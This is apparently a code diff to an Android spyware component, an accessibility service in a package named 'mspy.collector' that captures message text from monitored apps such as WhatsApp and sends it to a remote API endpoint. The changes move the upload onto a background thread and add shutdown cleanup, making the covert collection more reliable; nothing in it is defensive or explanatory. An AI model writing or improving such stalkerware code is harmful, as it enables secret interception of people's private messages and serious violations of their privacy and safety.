@@ -4,9 +4,12 @@ import android.accessibilityservice.AccessibilityService;
 import android.view.accessibility.AccessibilityEvent;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
 
 public class AccessibilityCollectorService extends AccessibilityService {
     private ApiClient apiClient;
+    private final ExecutorService executor = Executors.newSingleThreadExecutor();
     
     private static final String[] MONITORED_PACKAGES = {
         "com.whatsapp",
@@ -46,7 +49,8 @@ public class AccessibilityCollectorService extends AccessibilityService {
             payload.addProperty("timestamp", System.currentTimeMillis());
             
             android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + ": " + text.toString().substring(0, Math.min(50, text.length())));
-            apiClient.sendData("/data/apps", payload);
+            
+            executor.execute(() -> apiClient.sendData("/data/apps", payload));
         }
     }
     
@@ -74,4 +78,12 @@ public class AccessibilityCollectorService extends AccessibilityService {
     
     @Override
     public void onInterrupt() {}
+
+    @Override
+    public void onDestroy() {
+        if (executor != null && !executor.isShutdown()) {
+            executor.shutdown();
+        }
+        super.onDestroy();
+    }
 }
